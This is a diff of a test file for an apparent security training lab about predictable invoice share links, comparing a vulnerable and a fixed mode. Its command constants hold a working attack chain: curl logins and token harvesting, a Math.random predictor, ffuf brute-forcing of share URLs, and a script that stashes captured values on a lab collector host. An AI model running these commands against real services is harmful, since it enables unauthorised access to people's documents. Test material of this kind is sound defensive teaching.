@@ -1,7 +1,7 @@
 import { afterEach, beforeEach, test } from "node:test";
 import assert from "node:assert/strict";
 import { createHash } from "node:crypto";
-import { ORIGINS, a02Base, closeTraceCursors, demoFences, getPage, inAttacker, portalSql, presenterApi, resetA02Portal, traceCursor } from "./helpers.ts";
+import { ORIGINS, a02Base, closeTraceCursors, collectorLog, demoFences, getPage, inAttacker, portalSql, presenterApi, resetA02Portal, traceCursor } from "./helpers.ts";
 import type { TraceCursor } from "./helpers.ts";
 
 // random-share-link: "Share with your accountant" makes a public link to one invoice. Vulnerable's token is
@@ -18,7 +18,7 @@ const INVALID = /This link is not valid or has expired\./;
 
 const SHARES = (mode: Mode) =>
   `curl -s -o /dev/null -c ~/${mode}.jar -d customer=anna.berg -d secret=midsommar-pole-7 http://10.68.0.12:3000/v/${ID}/${mode}/login && T=$(for i in 1 2 3 4 5; do curl -s -b ~/${mode}.jar -X POST http://10.68.0.12:3000/v/${ID}/${mode}/invoices/NV-2021-0192/share | grep -o 'share/[^"<]*' | cut -d/ -f2; done) && echo $T`;
-const PREDICT = `P=$(/opt/tools/v8-random.py $T | head -1) && echo "Erik's next share link: share/$P"`;
+const PREDICT = `P=$(/opt/tools/v8-random.py $T | head -1) && [ -n "$P" ] && echo "Erik's next share link: share/$P"`;
 const STASH = `/opt/tools/use-cookie.py ${ID}/vulnerable $P`;
 const SWEEP = (mode: Mode) => `ffuf -s -w /opt/wordlists/hex4.txt -u http://10.68.0.12:3000/v/${ID}/${mode}/share/FUZZ -mr 'Erik Lund'`;
 const FFUF = (mode: Mode) => `${SWEEP(mode)} | /opt/tools/use-cookie.py ${ID}/${mode}`;
@@ -162,7 +162,10 @@ test("fixed: no state, no match in the sweep, and Erik's real 22-character link 
   assert.ok(Date.now() - started < 90_000);
   assert.equal(sweep.code, 1);
   assert.equal(sweep.err, "Nothing to stash: the value is empty.");
-  assert.equal((await fetch(`${ORIGINS.collector}/phish/use-cookie/fixed`, { redirect: "manual" })).status, 404, "nothing stashed");
+  // Nothing was stashed for this lesson (the stash may still hold another lesson's fixed value: one per mode, 10 minutes).
+  const page = await fetch(`${ORIGINS.collector}/phish/use-cookie/fixed`, { redirect: "manual" });
+  assert.doesNotMatch(page.headers.get("location") ?? "", new RegExp(`/v/${ID}/`), "nothing stashed for random-share-link");
+  assert.doesNotMatch(await collectorLog(), new RegExp(`use-cookie: ${ID}/fixed`));
   // A link older than 7 days is the 404 page.
   await portalSql(`UPDATE share_links SET created = now() - interval '8 days' WHERE scope = '${ID}/fixed'`);
   const old = await getPage(`${a02Base(ID, "fixed")}share/${erik}`);
